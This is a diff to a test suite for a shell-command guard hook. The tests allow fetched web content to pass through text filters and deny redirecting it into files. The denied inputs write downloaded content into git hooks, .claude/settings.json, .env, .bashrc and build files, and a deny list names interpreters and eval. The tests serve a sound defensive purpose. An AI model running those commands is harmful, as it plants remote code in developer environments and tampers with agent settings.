@@ -30,7 +30,7 @@ test("AC-1037-1: allows fetch output through known text filters", () => {
       "sed -n '1,3p'", "sed -e 's/x/y/g' -e '/z/d'", "sed -E 's/[a-z]+/x/'",
       "awk '{print $1}'", "awk 'NR > 3 {print $0}'", "awk '{getline; print $0}'",
       "sort", "uniq -c", "wc -l", "cut -d ':' -f 1",
-      "tr '[a-z]' '[A-Z]'", "less", "cat -n", "grep x | sort | uniq -c > rows.txt",
+      "tr '[a-z]' '[A-Z]'", "less", "cat -n", "grep x | sort | uniq -c",
     ].map((stages) => `${fetch} | ${stages}`),
   ]) allows(command);
 });
@@ -71,14 +71,40 @@ test("AC-1037-4: allows the everyday command corpus", () => {
     "until [ -f done.txt ]; do sleep 1; done", "if [ -f x ]; then cat x; else ls; fi",
     'case "$name" in *.txt) wc -l "$name" ;; *) ls ;; esac',
     `curl -sS ${address} | jq .`, `${fetch} | grep x`, `${fetch} | head -20`,
-    `${fetch} | jq -r .name | sort -u > names.txt`, `wget -qO- ${address} | wc -c`,
-    `${fetch} | sed 's/x/y/g' | tr x y`, `curl -o output.json ${address}`, `${fetch} > output.json`,
+    `${fetch} | jq -r .name | sort -u`, `wget -qO- ${address} | wc -c`,
+    `${fetch} | sed 's/x/y/g' | tr x y`, `curl -o output.json ${address}`, `${fetch} | cat`,
   ];
   assert.ok(commands.length >= 50);
   for (const command of commands) allows(command);
 });
 
 // These are guard inputs only. The hook processes the JSON without invoking a shell.
+test("AC-1037-3: denies fetch output redirected to files at any stage", async (t) => {
+  const source = "curl -s https://example.invalid/x";
+  for (const command of [
+    `${source} > .git/hooks/pre-commit`,
+    `${source} > .claude/settings.json`,
+    `${source} | cat > package.json`,
+    `${source} | jq . > Makefile`,
+    `${source} | cat > .husky/pre-commit`,
+    `${source} | cat > .env`,
+    `${source} | cat > node_modules/.bin/tsc`,
+    `${source} | grep x > /home/u/.bashrc`,
+    `${fetch} | grep x | sort | uniq -c > rows.txt`,
+    `${fetch} | jq -r .name | sort -u > names.txt`,
+    `${fetch} > output.json`,
+    `${fetch} > output.json | cat`,
+    `${fetch} | cat > output.json | wc -c`,
+    `${fetch} | cat >> output.json`,
+    `${fetch} | cat 2> errors.txt`,
+  ]) await t.test(command, () => denies(command));
+});
+
+test("AC-1037-1: allows pipelines with redirects to /dev/null", () => {
+  allows(`${fetch} 2>/dev/null | cat 2>/dev/null | wc -c 2>/dev/null`);
+  allows(`${fetch} | cat >/dev/null`);
+});
+
 test("#1037: blocks the listed execution and ambiguity cases", () => {
   for (const command of [
     ...["sh", "bash", "zsh", "node", "python", "perl", "ruby", "eval", "source", ".", "xargs", "env"]
